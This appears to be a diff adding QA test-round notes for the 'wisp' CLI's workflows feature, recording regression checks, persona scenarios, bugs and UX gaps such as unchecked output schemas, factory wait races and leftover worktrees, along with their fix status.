+| R3 #2 `--budget null` | holds: `5` → `None` |
+| R3 #3 `[n]`, R3 #9 / R6 #2 `.text` | hold: `SHOWSTEP a=x1 t=All done.` (no wisp block) |
+| R3 #4, R4 #5, R6 #5a validate | hold: the spaced name, `project: ./sub` and `mode: yolo` refused at validate |
+| R3 #10, R4 #9 `--json` | hold: `{"id":…,"state":"running","timedOut":true,…}` exit 124; `run --json` without `--wait` is JSON |
+| R4 #1 `--formula` | holds: `FONLY bob` |
+| R4 #11 not-found exit 4 | holds for `status`/`stop`/`edit` |
+| R5 #1 stopped factory exits 0 | holds: `never` → Stop → `you stopped it after 1 round`, `wait` exit 1 |
+| R5 #2 foreign formula | holds: URL formula setting `mode: auto` → `apply it with --trust`, exit 1 |
+| R5 #4 / R6 #6 foreach cap | holds: the 64 item lines show results, the cap is said once |
+| R6 #1 required output fields | holds: `✗ list its output lacks items`, `– show a task it needs failed`, exit 1 |
+| R6 #7 plan shows long values | holds: the whole 140-char prompt with `\| sh`, on its own line |
+| **R6 #9 CLI finds an agent's run** | **partly**: `workflows status <run id>` works, `wisp wait <run id>` still says `✗ no task <id>`, exit 4 (finding 3) |
+| R6 #14 `workflows stop` output | holds: `✓ stopping the run …` |
+
+Still open and seen again: R1 #7 (MCP spec `agent: "gpt-5"` starts and the step ends `it ended error`), R1 #18 (`Started
+the workflow workflow`; a stopped step shows `failed`), R2 #7 (trigger runs in scratch), R2 #12 (`show <step>` prints
+`▪ output (output: update wisp to see this)`; `it ended error` gives no reason), R3 #7, R4 #7 / R6 #12 (`ship <run>` →
+`Ship it works on worktree sessions`), R5 #11 (`workflows_status says where the run is` in the CLI), R6 #11 (branches
+`wisp/wtfan-fix-1-…`, not the item).
+
+### Scenarios
+
+| # | Persona: scenario | Result |
+|---|----------|--------|
+| 1 | Newcomer reading only `wisp help workflows`, `workflows <verb> --help`, `run --help`, the README: write, validate, run a 3-step workflow in a fresh repo; then a YAML with the usual slips (`needs: plan`, `promt`, `timeout: 10m`, `${{ steps.plan.output }}`, `${{ needs.plan.outputs.x }}`, `agent: Claude`) | PASS to run it (`workflows set release '<tasks JSON>'`, `run release --wait`, steps in `/tmp/wf7/new`); validate names every slip with its path and suggests `claude`. **GAP**: nothing in the CLI help says where workflows are declared or shows one (finding 10); type errors print twice, and `timeout` doesn't name its unit (finding 11) |
+| 2 | A week of use: 24 runs of `tiny`/`dbg`/`sch`, then `ls`, `ls --workflow`, archive an old run, `ls --json` sizes | **GAP**: `ls`'s 50 rows hold about 8 runs, steps mixed in; archiving a run leaves its steps listed; `ls --json` is 132 KB for 50 rows (finding 8) |
+| 3 | Debugging a failed run: `dbg` (`judge` needs `verdict`, `retries: 1`) fails; find which step and why, open its transcript, fix the prompt, retry only it | PASS for which/why (`✗ judge its output lacks verdict`) and `--retry judge` (report then got `ok`). **GAP**: the step's prompt can't be changed for the retry (finding 5); the retry isn't told what was missing (finding 6); `show <judge task>`, `ls` and `ls --state error` hide the failure (finding 7) |
+| 4 | Outputs end to end: `sch` = `list` (schema: `items` array of objects, `count` integer, `flag` boolean, `level` string, all required) → `each` (`foreach` over items, `if: ${{ item.ok }}`) and `if:` on numbers (`>=`, `>`), booleans (`flag`, `!flag`), strings with `&&`/`\|\|` → `sum` | PASS for numbers, booleans, strings, `&&`, `\|\|`, `!`. **FAIL**: `if: ${{ item.ok }}` skips the whole fan-out (finding 1); an answer with `flag: "false"`, `count: "2"`, `items: "a.js, b.js"` passes the schema and takes the `flag`-true branch (finding 2) |
+| 5 | Lead agent (its own MCP) writing specs with the usual mistakes: `needs: "a"`, `timeout: "10m"`, `agent: "gpt-5"`, `depends_on`, a top-level `steps` list, `timeout: 600`, `${{ steps.a.output }}`, `foreach` without `${{ }}` | PASS: `depends_on`/`steps` refused with the field list, `steps.a` refused with what reads, `foreach` without `${{ }}` works. **GAP**: `needs`/`timeout` type errors name no field (finding 11); `gpt-5` starts (R1 #7) |
+| 6 | Git: `wtfan` (`list` → 3 `fix` steps with `worktree: true` → codex review), `wisp ship <fix[2] task> --draft`, `ship <run>`, then tidy up | PASS: each fix in its own worktree, the PR opened (fake gh). **GAP**: 3 worktrees and branches stay after the run and after archiving it; `worktrees sweep` removes 0 (finding 9); `ship <run>` (R4 #7) |
+| 7 | Stop mid fan-out: `wtslow`'s 3 gated `fix` steps running, `workflows stop`, then `ls --state running`, processes, worktrees | PASS: all 3 agents gone in under 4 s, `ls --state running` has none of them, `after` skipped, `wait <step>` exit 1. **GAP**: the 3 empty worktrees stay until `worktrees clean --ids …`, their branches after that (finding 9) |
+| 8 | Rerun with one input changed: `run req version=2.0`, then `rerun <run> version=3.0` | **GAP**: usage, exit 2, no reason (finding 12) |
+| 9 | CI: `run dbg --wait --json` on a failing run | PASS: `state failed`, each step's `why` and `task`, exit 1 |
+| 10 | Two `.wisp/` files declare `tiny` | PASS: `✗ workflow.tiny is declared twice: dup.wisp.yml:3 and wisp.yml:16`, plan and apply exit 1 |
+| 11 | See the setup: `wisp graph`, `wisp fmt --check` | `fmt` PASS. **FAIL**: `graph` has no edges: `kick → tiny`, `kev → ev` missing (finding 13) |
+| 12 | Trigger event → inputs (`kev` → `ev`) | PASS (R1 #11); runs in scratch (R2 #7) |
+
+### Status (fix/wf-r8)
+
+| Finding | Status |
+|---|---|
+| 1 `if:` on `item` skips the whole fan-out | fixed: decided per item |
+| 2 output types unchecked; `"false"` is true | fixed: a field of the wrong type fails the step like a missing one; "false"/"0"/"no" read false |
+| 3 `wisp wait <agent run id>` | fixed: waits on its task (the run's view names its `owner`) |
+| 4 `rerun <run>` hints `attach` | fixed: `wisp wait` / `workflows status` |
+| 6 a retry resends the same prompt | fixed: it says what the last try didn't do |
+| 7 `ls --state error` refused | fixed |
+| 5, 8–13 | open |
+
+### Findings (round 7)
+
+1. **bug, med**: an `if:` that reads `${{ item }}` on a `foreach` step skips the whole fan-out.
+   - `each: { foreach: "${{ tasks.list.output.items }}", if: "${{ item.ok }}", … }` with `items` = `[{name: a.js, ok:
+     true}, {name: b.js, ok: false}]` → `– each  if: ${{ item.ok }} was false`; no item ran, run `done`, exit 0.
+     `validate` passes it.
+   - Cause: `plugins/workflows/core/src/lib.rs:400-404` evaluates `n.spec.when` on the foreach node before `fan_out`
+     makes the items, with no `item` in `scope`.
+   - Expected: `if:` filters per item (GitHub-style), or `check` refuses `item`/`index` in a foreach step's `if`.
+2. **bug, med**: an `output` schema's types aren't checked, and the string `"false"` is true.
+   - With `required: [items, count, flag, level]` typed `array/integer/boolean/string`, the answer `{"items":"a.js,
+     b.js","count":"2","flag":"false","level":7}` passes: `✓ list`, then `boolt` (`if: flag`) ran and `boolf` (`if:
+     !flag`) was skipped. Agents often write `"false"`.
+   - Cause: `missing_output` (`core/src/lib.rs:704`) checks `required` only; `expr::truthy` (`api/src/expr.rs:107`) is
+     true for any non-empty string.
+   - Expected: a value of the wrong type fails the step like a missing field (retried while it has retries).
+     `plugins/workflows/README.md` "Not yet: A schema-typed output: it is asked for, not checked" is half stale.
+3. **bug, low (R6 #9 partly)**: `wisp wait <agent run id>` still says `✗ no task 01a231bbb817…`, exit 4, while
+   `workflows status` finds the same id. A user told the run's id by the agent can't block on it. Code:
+   `crates/wisp/src/scripted.rs:183` (`attach::until_seen` on a task id only).
+4. **bug, low (R4 #6 on another path)**: `wisp rerun <run>` prints `wisp attach <new> follows it`. `attach` on that
+   run printed 0 bytes and exited 0 (`wisp wait` and `workflows status` work). Code: `rerun_hint`,
+   `crates/wisp/src/tasks_cli.rs:637`.
+5. **UX gap, med**: a failed step can't be fixed and retried.
+   - `workflows edit <run> --change '{"judge":{"prompt":"…"}}'` → `the run ended: retry a step or add one`. With
+     `--retry judge` too → `judge has started: only a step that hasn't can change (skip it, and add another)`.
+   - Adding `judge2` doesn't help: `report` needs `judge`. The only path is editing the YAML, `apply`, and running the
+     whole workflow again (`gather` included).
+   - Expected: `--change` on a failed or skipped step together with `--retry` it.
+6. **UX gap, med**: a retry after a contract failure sends the same prompt.
+   - `judge` (`retries: 1`) lacked `verdict` twice; both attempts got the same prompt, in a new session, with no word
+     that the last answer lacked `verdict`.
+   - Expected: the retry says what was wrong (`your last answer had no output block with verdict`), or it resumes that
+     session.
+7. **UX gap, med**: outside `workflows status`, a failed step looks fine.
+   - `ls --workflow dbg` lists the failed `judge` tasks as `review`, with 2 identical `dbg · judge` rows (no attempt
+     number).
+   - `wisp show <judge task>` shows `[review]` and `✓ Fake claude finished`, with nothing about `its output lacks
+     verdict`.
+   - `ls --state error` → `unknown state error: use running, waiting, review, done or needs`, though `ls` prints
+     `error` for the run.
+   - The text `workflows status` has no task column, so a step's transcript needs `--json` (R3 #7).
+8. **UX gap, med**: a week of runs buries `wisp ls`.
+   - After 24 runs of 3 workflows, `ls`'s newest 50 rows held about 8 runs, steps mixed among them. There's no option to
+     list runs only, or a run with its steps folded.
+   - Archiving is `wisp runtime archive <run> --archived` (not in `wisp help`; `--archived` has no description), and it
+     leaves the run's 5 steps in `ls`.
+   - `ls --json` is 132 KB for 50 rows and 461 KB with `--all` (212 rows). `workflowRuns` (each run's whole spec and
+     every step's output) is a third of it.
+9. **UX gap, med**: a run's step worktrees stay until you clean them by hand.
+   - After `wtfan` (3 `worktree: true` steps) and a stopped `wtslow`, `git worktree list` had 6 extra worktrees and 6
+     branches, most with no change. `worktrees sweep` → `removed 0`, and archiving the run frees nothing.
+   - `worktrees clean --ids <3 ids>` removed the folders. Branches `wisp/wtslow-fix-*` stay, pointing at `main` with
+     no commits.
+   - On the way: `worktrees done list` → `needs --sizes or --no-sizes`; `worktrees remove` takes `--worktree JSON --opts
+     JSON` with no description.
+   - Expected: `wisp workflows clean <run>` (or archive / a run's end) drops step worktrees and branches with no change,
+     and says which ones it kept.
+10. **UX gap, low**: a newcomer can't find how to declare a workflow from the CLI.
+    - `wisp help workflows` lists 8 verbs. Nothing says workflows go under `workflows:` in `.wisp/wisp.yml`, or that
+      `wisp run <name>` runs one, and no YAML example appears. `wisp help formula` and `wisp help wisp.yml` → `no command
+      or plugin named …`. The root README names workflows once, with no example.
+    - `workflows run --help` is written for an agent (`under this task`, `--task`, "Make every prompt self-contained";
+      R3 #11).
+    - `wisp export workflow` dumps every workflow in the list form (`- name: big70` plus 70 lines of its input), while
+      the docs and `.wisp/` use the map form.
+11. **UX gap, low**: type errors print twice, and only the field-less one reaches an agent.
+    - `validate`: `needs: plan` → `tasks.build.needs: should be array, not "plan"` **and** `workflows.rel: invalid
+      type: string "plan", expected a sequence`. `timeout: "10m"` → `should be integer or null`, without "minutes".
+    - MCP `workflows_run` gets only the second: `workflows.run: invalid type: string "a", expected a sequence`, and
+      `"10m", expected u64`. That is R4 #10's field-naming half, still open.
+12. **UX gap, low**: `wisp rerun <run> version=3.0` prints the usage, exit 2, with no reason. Expected: `rerun runs it
+    with the same inputs: wisp run req version=3.0`, or take `k=v` overrides.
+13. **bug, low**: `wisp graph` ("the folder's references") draws no edges. Triggers `kick` (`workflow: tiny`) and `kev`
+    (`workflow: ev`) appear as bare nodes, and `grep -- '->'` finds nothing.
+
+## Round 8 (2026-12-01)
+
+Run on a scratch wisp (`target/debug/wisp` at cd1c16e2, copied to `/tmp/wf8/bin/wisp`, port 4996, `HOME=/tmp/wf8/home`,
+`env -i`). Every `WISP_*_BIN` is `wisp-fake-agent`, `WISP_GH_BIN` is `wisp-fake-gh`. The server's fake agent reads
+`FAKE_CREW_BLOCK_FILE=/tmp/wf8/block.json` (an `output` block, switched per scenario) and `FAKE_GATE=/tmp/wf8/gate`. Repo
+`/tmp/wf8/repo` (origin the local bare `/tmp/wf8/remote.git`): its `.wisp/` holds round 7's files plus `r8.wisp.yml`
+(factory `gfac`, workflows `rel mx long`); formulas outside it in `/tmp/wf8/f/*.yml` (`slips c0 t sk fn tr ty bd`), run
+with `--formula`. `/tmp/wf8/repo2` for the folder and two-repo checks. A URL formula was served from `python3 -m
+http.server 4997 --bind 127.0.0.1`. The lead agent's MCP calls go to `/api/mcp` with a running lead task's headers
+(`/tmp/wf8/hmcp.py`). `w` is `/tmp/wf8/w`, `x` the same plus `[exit=N]`.
+
+### Regression check
+
+| Earlier finding | Now |
+|---|---|
+| R1 #1 `wisp run` ignores the folder | holds: `project /private/tmp/wf8/repo`, every step's `cwd` the repo |
+| R1 #2 retry a cut run / `rerun` | holds: after a restart, `workflows edit <run> --retry a` ran a → b → c, `done` |
+| R1 #3 budget | holds: `– b the run's budget ($0.005) is spent`, `failed`, exit 1 |
+| R1 #4 status right after run | holds: `state starting` |
+| R1 #6 `${{ }}` in agent | holds: `pick ag=nosuch` → `✗ a it ended error`, exit 1 |
+| R1 #13 unknown input, stray words | holds: `tiny has no input isue` (1), `takes name=value inputs, not "please now"` (2) |
+| R2 #1 apply merges | holds: removing `long.c` → `tasks/c: {…} → —` |
+| R2 #2, #3 `--wait` stopped / `--timeout` | hold: `wait` on a stopped run exit 1; `run slow --wait --timeout 3 --json` → `{"id":…,"timedOut":true,…}` exit 124 |
+| R2 #5 reply to a run task | holds: refused with edit/stop/rerun |
+| R2 #11 `workflows remove nosuch` | holds (exit 1) |
+| R3 #1 MCP folder | holds: `wisp mcp` in `repo2` → steps in `/private/tmp/wf8/repo2` |
+| R3 #3 `[n]`, R3 #9 / R6 #2 `.text` | hold: `SHOWSTEP a=x1 t=All done.` |
+| R3 #4, R4 #5, R6 #5a validate | hold: spaced name, `project: ./sub`, `mode: yolo` refused |
+| R4 #1 `--formula` | holds: `FONLY bob` |
+| R4 #11 not-found exit 4 | holds for `status`/`stop` |
+| R5 #1 stopped factory exits 0 | holds: `never` → reply `2` → (a moment later) `✗ review · you stopped it after 1 round`, exit 1 |
+| R5 #2 foreign formula | holds: URL formula with `mode: auto` → `apply it with --trust`, exit 1 |
+| R5 #4 / R6 #6 foreach cap | holds: 64 item lines with results, `each: 6 more items left out (at most 64)` once |
+| R6 #1 required output fields | holds |
+| R6 #9 / R7 #3 agent's run from the CLI | holds: `workflows status <run>` (`owner` = lead) and `wisp wait <run>` → `workflow run …: done`, exit 0 |
+| R6 #14 `workflows stop` output | holds |
+| R7 #1 `if:` on `item` | holds: `✓ each[1]`, `– each[2] if: ${{ item.ok }} was false` |
+| R7 #2 output types | holds: `✗ list its output lacks count as a whole number, flag as true or false, items as a list, level as a text` |
+| R7 #4 `rerun` hint | holds: `wisp wait <id> waits for it · wisp workflows status <id> says where it is` |
+| R7 #6 retry says why | holds: the retry's prompt ends `(Your last try didn't do: try 1 failed: its output lacks verdict.)` |
+| R7 #7 `ls --state error` | holds |
+
+No regressions. Still open and seen again: R1 #18 (a stopped step shows `failed`), R2 #6 (repo2's `.wisp/` declaring
+`tiny` replaced repo's `tiny`; `wisp run tiny` in repo then ran repo2's `only` step), R2 #12 (`(output: update wisp to see
+this)` under a plain `--wait`; `it ended error` gives no reason), R5 #11 (`workflows edit` prints `ok true` / `said …
+workflows_status says where the run is`), R6 #3 (`wait` right after a factory's Stop reply exits 0), R6 #4b (`n=abc` for a
+numeric input accepted), R6 #11 (type errors print twice).
+
+### Scenarios
+
+| # | Persona: scenario | Result |
+|---|----------|--------|
+| 1 | Release manager: `rel` (inputs `version: null`, `dry: false`, `n: 3`; `if:` on `inputs.dry`, `!inputs.dry`, `inputs.n > 2`) from the CLI (`dry=true n=10`, defaults, `dry=false n=2`) and from a lead agent's MCP (`{"dry": false, "n": 1}`, `{"dry": "false", "n": "5"}`, no inputs) | PASS: each branch as expected on both paths; a missing `version` refused. The agent's refusal reads `rel needs version=…` (CLI wording) |
+| 2 | Compare two agents one at a time: `mx` (`matrix: { agent: [claude, codex] }`, `concurrency: 1`, gated) → `judge` | PASS: one `try` running, the other `waiting`; the judge got both `{matrix, output, state}` |
+| 3 | Matrix of two keys (`agent × size`, `concurrency: 2`) → `pick` reading `${{ tasks.try.output[0].output.n }}` | PASS: 4 tries, `first=3`. `${{ tasks.try.output.length }}` reads empty and validate passes it (finding 5) |
+| 4 | Laptop restart mid-run: `long` (a gated), kill the server, start it, `status`, `wait`, `edit --retry a` | PASS: `state stopped`, note says how to pick it up, `wait` exit 1, retry ran a → b → c. Nits in finding 8 |
+| 5 | Change while running: `long` running, remove `c` and change `b`'s prompt, `apply`, then `rerun` | PASS for the running run (kept its spec). **GAP**: `rerun` runs the old spec too, silently (finding 6) |
+| 6 | Day-to-day edit loop: change a prompt in `.wisp/r8.wisp.yml`, `wisp run long` without `apply` | **GAP**: the old applied prompt ran, nothing says the file changed (finding 4) |
+| 7 | CI script: `run tiny/cheap --wait --json` (stdout only), then `wisp wait <id>` / `--json` as the run hint says | PASS for `run --wait --json` (clean JSON, steps with `task` and `why`, exit 0/1). **GAP**: `wisp wait <run>` shows no step and `--json` prints the raw task row (finding 2) |
+| 8 | YAML slips: `if:` without `${{ }}`, `tasks.lst`, `inputs.verion`, a self-need, a read without `needs`, `retries: -1`, `matrix: { agent: claude }`, `concurrency: 0`, `budget: 5`, `foreach` over a number, `contains()` in `if:`, `tasks.a.output.cuont` (schema has `count`) | PASS for names, self-need, missing `needs`, `retries`, `matrix`, foreach over a number (`gave a number, not a list` at run). **FAIL**: `budget: 5` / `{ dollars: 5 }` / `{ usd: "5" }` accepted and give no budget (finding 3). **GAP**: a field the schema doesn't have passes (finding 5); `contains()` → `',' isn't part of an expression` (finding 7) |
+| 9 | Review gate: `en` (`judge` output `verdict` `enum: [APPROVE, REJECT]`, `score` 0–10, `files` strings) → `ship` if APPROVE, `redo` if REJECT; the agent says `verdict: "maybe"`, `score: 42`, `files: [1, 2]` | **FAIL**: `✓ judge`, both branches skipped, run `done`, exit 0 (finding 1) |
+| 10 | Hung agent: `tmo` (`timeout: 1`, `retries: 1`, gated) | PASS: stopped at 60 s, retried, `✗ a it ran past its timeout` (2 attempts), `b` skipped, exit 1, no agent left |
+| 11 | CI runs a factory: `"GFRUN do it" --factory gfac --wait` (review station gated); same with `itr` | **FAIL**: returns `[review]`, exit 0, after the build station while the factory is still running (finding 9, 2 of 2) |
+| 12 | Stop one step by its id from `ls`: `wisp stop <long · a task>` | PASS: `a failed`, `b skipped`, run `failed`, `wait` exit 1 |
+| 13 | Lead agent hears back: two `rel` runs from its MCP while it runs | PASS: one queued message per run with each step's state. Both read `the workflow rel ended done (…)` with no run id or inputs (finding 8) |
+
+### Status (fix/wf-r9)
+
+| Finding | Status |
+|---|---|
+| 1 `enum`, `minimum`/`maximum`, `items` unchecked | fixed: each fails the step like a wrong type |
+| 2 `wisp wait <run>` shows nothing of the run | fixed: the same steps and reasons (and `--json` view) as `run --wait` |
+| 3 a budget that isn't `{ usd: n }` means none | fixed: refused at validate |
+| 5 an output field the schema doesn't declare | fixed: validate names the fields it has |
+| 8 literal `<run>` in the restart note | fixed |
+| 9 `--factory F --wait` returns after the first station | fixed: a factory still running isn't settled |
+| 4, 6, 7, rest of 8 | open |
+
+### Findings (round 8)
+
+1. **bug, med**: an `output` schema's `enum`, `minimum`/`maximum` and `items` aren't checked, so a judge's bad verdict
+   ends the run `done`.
+   - `en.judge` output `{ verdict: { type: string, enum: [APPROVE, REJECT] }, score: { type: integer, minimum: 0,
+     maximum: 10 }, files: { type: array, items: { type: string } } }`, all required. The answer `{"verdict":"maybe",
+     "score":42,"files":[1,2]}` → `✓ judge`, `– ship … was false`, `– redo … was false`, `done`, exit 0. A review gate
+     whose two branches are both skipped reads as a pass in CI.
+   - Expected: a value outside `enum`, out of range, or a list item of the wrong type fails the step like a wrong type
+     (retried with the reason). Code: `plugins/workflows/core/src/lib.rs:713` `missing_output` checks only the
+     top-level `type` of each property.
+2. **UX gap, med**: `wisp wait <run>`, the command `run` and `rerun` print, shows nothing of the run.
+   - On a done `mx` run: `◌ mx (workflow) [review] <id>` / `ran with @… · from …`. On a failed `dbg` run: `[error]` and
+     the same line, exit 1, with no failed step or why. `run --wait` prints every step's line and result.
+   - `wisp wait <run> --json` prints the raw task row (`agent`, `ext`, `queue`, `mode: auto`, `state: running`,
+     `timedOut`), not the run (`state`, `steps[].why`, `steps[].task`) that `run --wait --json` prints. A script that
+     starts with `run --json` and waits with `wait <id> --json` must parse two shapes and can't find the failed step.
+   - Expected: `wait` on a run task prints what `run --wait` prints, text and JSON. Code: `crates/wisp/src/scripted.rs`
+     `wait_shown` → `shown` (a task's view) for a held run.
+3. **bug, med**: a `budget` that isn't `{ usd: <number> }` is accepted and means no budget.
+   - `budget: 5`, `budget: { dollars: 5 }` and `budget: { usd: "5" }` pass `validate` and `plan`; `run b5` → `done`,
+     `workflows status --json` → `"budget": null`. `wisp workflows set bx … --budget 5` saves `budget 5`. The user who
+     capped spend has no cap, and nothing says so.
+   - Expected: refused at validate (`budget: { usd: 5 }`), as `retries: -1` is. Code: `WorkflowSpec.budget` is a bare
+     `Value`; `plugins/workflows/core/src/lib.rs:365` reads `b.get("usd").as_f64()` and drops anything else.
+4. **UX gap, med**: `wisp run <name>` runs the applied workflow even when `.wisp/` now says something else.
+   - Changed `long.b`'s prompt to `LONGB3 edited not applied` in `.wisp/r8.wisp.yml`, then `wisp run long --wait` →
+     `done`; the agent got `LONGB2 changed` (the applied one). Nothing printed. "Fix the YAML, run again" is the core
+     loop, and the fix silently doesn't run.
+   - Expected: from a folder whose `.wisp/` declares the workflow differently, say `long in .wisp/ differs from the
+     applied one: wisp apply (or --formula .wisp/…)`, or refuse; `wisp plan` already computes the diff. Code: `wisp run`
+     in `crates/wisp/src/tasks_cli.rs` (the workflow name path).
+5. **UX gap, med**: a field the step's schema doesn't have passes `validate`, and reads empty.
+   - `ty`: `a`'s schema is `{ count: integer }`; `b: if: ${{ tasks.a.output.cuont > 0 }}` and `c: prompt: n=${{
+     tasks.a.output.cuont }}` → `✓ 1 resource`; at run `– b if: … was false`, `c` got `TYC n=`. Same for `${{
+     tasks.try.output.length }}` on a matrix step (empty).
+   - Expected: validate refuses a field outside a declared `properties` (`a's output has no cuont (count)`), as it does
+     for `tasks.lst` and `inputs.verion`. Code: the expression check in `plugins/workflows/core/src/lib.rs` `check`.
+6. **UX gap, low**: `wisp rerun <run>` runs the spec the old run had, even after `apply` changed it.
+   - `long` changed (c removed, b's prompt changed) and applied; `rerun <old run>` → `(the workflow again)`, ran `a, b,
+     c` with `LONGB`. Nothing says it's the old version. Code: `tasks_cli.rs:610` `rerun_workflow` sends `v.now`/`spec`.
+   - Expected: say which one runs (`the spec it ran with; the workflow changed since: wisp run long for the new one`),
+     or rerun the saved workflow with the run's inputs.
+7. **missing feature, low**: `if:` has no string tests. `if: "${{ contains(tasks.a.output.text, 'done') }}"` → `✗
+   tasks.b: ',' isn't part of an expression`. Checking an agent's text ("FAIL", a file name) needs `contains`/
+   `startsWith`, and the error should say functions aren't supported and list the operators (the guide's line 103 does).
+8. **UX gap, low**: assorted.
+   - After a restart the run's note says `wisp workflows edit <run> --retry <step>` with a literal `<run>`, though it
+     knows the id.
+   - A run cut by a restart lists as `review` in `ls` (and isn't in `ls --state error`), while one stopped with
+     `workflows stop` lists as `error`; both are `stopped`.
+   - Two runs of one workflow send the lead identical headers (`the workflow rel ended done (…)`) with no run id or
+     inputs.
+   - An agent's `workflows_run { name: rel }` without inputs → `rel needs version=…` (CLI syntax; the agent passes
+     `inputs: { version }`).
+   - `wisp workflows set adhoc '{"tasks":{"a":{…}}}'` → `unknown field a`; the positional is the tasks map, and the
+     message could say so.
+   - `concurrency: 0` runs with no limit; only `workflows set --help` says so.
+9. **bug, med**: `wisp "<prompt>" --factory <f> --wait` returns after the first station, exit 0.
+   - `"GFRUN do it" --factory gfac --wait --timeout 40` (review station gated) → `◌ GFRUN do it [review]`, exit 0,
+     while `ls` shows it `running` and `wisp wait <id>` then says `▦ gfac: ✓ build · ● review`, exit 124. Same with
+     `itr` (build → checks → review). A CI job that runs a factory reads success before checks or review ran.
+   - The same race as R6 #3: between stations the factory's task is briefly `review`, and `wait` takes that as ended.
+   - Expected: `wait` (the launch's and `wisp wait`'s) ends only when `ext["wisp.factory"]` is over. Code:
+     `crates/wisp/src/scripted.rs:214` `wait` (`settled(t)` ignores the factory state); `commands.rs:293`.
+
+## Round 9 (2026-12-01)
+
+Run on a scratch wisp (`target/debug/wisp` at 7e61d851, copied to `/tmp/wf9/bin/wisp`, port 4998, `HOME=/tmp/wf9/home`,
+`env -i`). Every `WISP_*_BIN` is `wisp-fake-agent`, `WISP_GH_BIN` is `wisp-fake-gh`; the server's fake agent reads
+`FAKE_CREW_BLOCK_FILE=/tmp/wf9/block.json` (switched per scenario) and `FAKE_GATE=/tmp/wf9/gate`. Repo `/tmp/wf9/repo`
+(origin the local bare `/tmp/wf9/remote.git`): `.wisp/wisp.yml` (factory `gfac`, workflows `en tiny long fe`) and
+`.wisp/r9.wisp.yml` (`wt files par multi pick bud`); formulas outside it in `/tmp/wf9/f/*.yml`. The user's MCP is `wisp
+mcp` (`/tmp/wf9/mcp.py`); the lead agent's calls go to `/api/mcp` with a running task's headers (`/tmp/wf9/hmcp.py`).
+`x` is `/tmp/wf9/x` (the wrapper plus `[exit=N]`).
+
+### Regression check
+
+| Earlier finding | Now |
+|---|---|
+| R1 #1 folder, #2 retry a cut run | holds: steps in `/private/tmp/wf9/repo`; after a restart `workflows edit <run> --retry a` ran a → b, `done` |
+| R1 #3 / R8 #3 budget | holds: `– c the run's budget ($0.015) is spent`, exit 1; `budget: { dollars: 5 }`, `{ usd: "5" }`, `--budget 5` refused (`write { usd: <dollars> }`) |
+| R1 #13 unknown input, stray words | holds: `tiny has no input wh: it takes who=…` (1), `takes name=value inputs, not "extra words"` (2) |
+| R2 #5 `reply <run>` | holds: refused, names edit/stop/rerun |
+| R2 #11 `workflows remove nosuch` | holds |
+| **R4 #11 not-found exits / wording** | **partly open**: `status`/`stop`/`edit nosuch` exit 4 with plain wording, but `wisp workflows run --name nosuch` → exit 1 and agent wording (`pass \`spec\` … workflows.list has yours, workflows.starters …`), and `workflows set zz --tasks '{a:'` still says `invalid type: string "{a:", expected a map` (finding 2) |
+| R6 #1 required, R7 #2 types / R8 #1 enum, range, items | holds: `✗ judge its output lacks files as a list of a text, score within its minimum and maximum, verdict as one of APPROVE, REJECT`, `ship` skipped, exit 1; a good answer runs `ship` |
+| R6 #2 `.text` | holds: `TINYB got All done.` |
+| R7 #1 `if:` per foreach item | holds: `– each[2] if: ${{ item != 'skip' }} was false`, others ran |
+| R7 #7 `ls --state error` | holds |
+| R8 #2 `wisp wait <run>` | holds: step lines and reasons, exit 1; `--json` is the run's view (`steps[].out`, `why`) |
+| R8 #5 a field the schema lacks | holds: `a's output has no cuont (its schema says count)` (but see finding 5: other paths after the step still pass) |
+| R8 #8 literal `<run>` | holds: the restart note names the run's id |
+| **R8 #9 `--factory F --wait`** | **regressed / not fixed on this path** (finding 1): returns `[review]`, exit 0, in 0 s; `wisp wait <id>` is fixed |
+
+Still open and seen again: R1 #8 (a step's output carries no task, worktree or branch — also for a single
+`worktree: true` step: `${{ tasks.fix.output.task }}` reads empty and the next step runs in the main checkout, so it can't
+see the fix; `two-ways`' `pick` the same), R1 #18 (a stopped step shows `failed`), R3 (`wisp workflows run tiny` →
+`doesn't take "tiny" here`), R5 (`it ended error` gives no reason: `agent: ${{ inputs.agent }}` with `agent=cluade`),
+R5 #11 (`workflows edit` prints `ok true` / `said … workflows_status says …`), R6 #11 (type errors print twice:
+`needs: a`), R1 #7 (`matrix: { agent: [claude, cluade] }` passes validate), R8 #8 (lead messages carry no run id).
+
+### Scenarios
+
+| # | Persona: scenario | Result |
+|---|----------|--------|
+| 1 | Fixer: `wt` (`fix` with `worktree: true` → `check` reads `${{ tasks.fix.output.text }}`) | **GAP** (R1 #8, still open): `fix` edited `math.js` in `~/.wisp/worktrees/repo-…` (uncommitted, branch `wisp/wt-fix-…`); `check` ran in the main checkout; nothing in `run --wait`, `status --json` or the output names the worktree or branch |
+| 2 | Per-file fan-out from the CLI: `files` (`inputs: { files: [] }`, `foreach: ${{ inputs.files }}`), `wisp run files 'files=["a.js","b.js"]'`, `files=a.js,b.js` | **FAIL**: `✗ each foreach: ${{ inputs.files }} gave a text, not a list`, exit 1, both forms; the same via `workflows run --inputs '{"files":[…]}'` and MCP works (finding 3) |
+| 3 | Limit parallel agents, stop, rerun: `par` (`concurrency: 2`, 3 gated steps → `d`), `wisp stop <run>`, `rerun <run> --wait` | PASS for the limit (2 running, `c` waiting), stop (`a`, `b` stopped, no agent left, `wait` exit 1) and rerun (done). **GAP**: `rerun --wait` prints a `Reruns` table, no step or why; `--json` another shape (finding 4) |
+| 4 | Multi-prompt step and agent picked by input: `multi` (`steps: [..]`), `pick agent=codex` | PASS: `MULTI0`, `MULTI1`, `MULTI2` in one task; codex ran. `agent=cluade` → `it ended error` (R5, open) |
+| 5 | Spend cap then raise it: `bud` (`budget: { usd: 0.015 }`, three $0.01 steps), `workflows edit <run> --budget '{"usd":1}' --retry c` | PASS: `c` left out by the budget, exit 1; after the edit `c` ran, `done` |
+| 6 | YAML slips: `needs: a`, `agent: cluade`, no `prompt`, `timeout: "5m"`, `retries: "2"`, a duplicate step key, a bad indent, `n = 2`, `task.a…`, `tasks.a.outputs.n`, `tasks.a.result`, `steps:` for `tasks:`, an output schema with `type: int` and `required: [m]` | PASS for most (each named, with a fix). **FAIL**: `tasks.a.outputs.n` and `tasks.a.result` pass validate and read empty (finding 5); the output schema's own mistakes pass and the step can never succeed (finding 6); the duplicate key says `set DuplicateKeyPolicy in Options if acceptable` (finding 9) |
+| 7 | User's harness over `wisp mcp`: `workflows_run {name: files, inputs: {files: [..]}}`, `workflows_status`, then `workflows_run en` + `wisp_wait` | PASS for run/status (list input works here). **GAP**: `wisp_wait` on the run says `en (workflow) [error] <id>`, no failed step or why (finding 7) |
